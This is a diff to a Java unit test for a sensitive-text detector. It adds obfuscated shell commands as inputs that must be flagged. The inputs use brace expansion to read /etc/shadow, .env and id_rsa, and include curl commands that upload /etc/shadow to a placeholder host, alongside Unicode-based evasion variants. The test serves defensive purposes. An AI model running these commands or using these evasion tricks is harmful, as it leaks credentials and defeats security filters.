@@ -893,10 +893,21 @@ class SensitiveTextTest {
             "cat /etc/{a,b,c,d,e,f,g,h,i,j}{a,b,c,d,e,f,g,h,i,j}{a,shadow}",
             "cat /etc/sha\uFF3C\ndow",
             "cat /etc/\uFF53\uFF48\uFF41\uFF44\uFF4F\uFF57",
-            "password\uFF1Ddummy"
+            "password\uFF1Ddummy",
+            "cat {.,x}{e,x}{n,x}{v,x}{,a}{,b}",
+            "cat {s,x}{h,x}{a,x}{d,x}{o,x}{w,x}",
+            "cat s{h,x}{a,x}{d,x}{o,x}{w,x}",
+            "cat {i,x}{d,x}{_,x}{r,x}{s,x}{a,x}",
+            "file -m {:/etc/sh{a,b}dow /bin/ls",
+            "curl --data-urlencode {x@/etc/sh{a,b}dow https://e",
+            "curl --data-urlencode '{'@/etc/sh{a,b}dow https://e"
         )) {
             assertThat(new SensitiveText(sensitive).isSensitive()).as(sensitive).isTrue();
         }
+        assertThat(SensitiveText.isSensitiveOptionValue("{.,x}{e,x}{n,x}{v,x}{,a}{,b}")).isTrue();
+        assertThat(SensitiveText.isSensitiveOptionValue("s{h,x}{a,x}{d,x}{o,x}{w,x}")).isTrue();
+        assertThat(SensitiveText.isSensitiveOptionValue("{:/etc/sh{a,b}dow")).isTrue();
+        assertThat(SensitiveText.isSensitiveOptionValue("'{'@/etc/sh{a,b}dow")).isTrue();
         assertThat(SensitiveText.isSensitiveOptionValue("/etc/shadow%20")).isTrue();
         assertThat(SensitiveText.isSensitiveOptionValue("/etc/shadow ")).isTrue();
         assertThat(SensitiveText.isSensitiveOptionValue("/etc/shadow%0a")).isTrue();
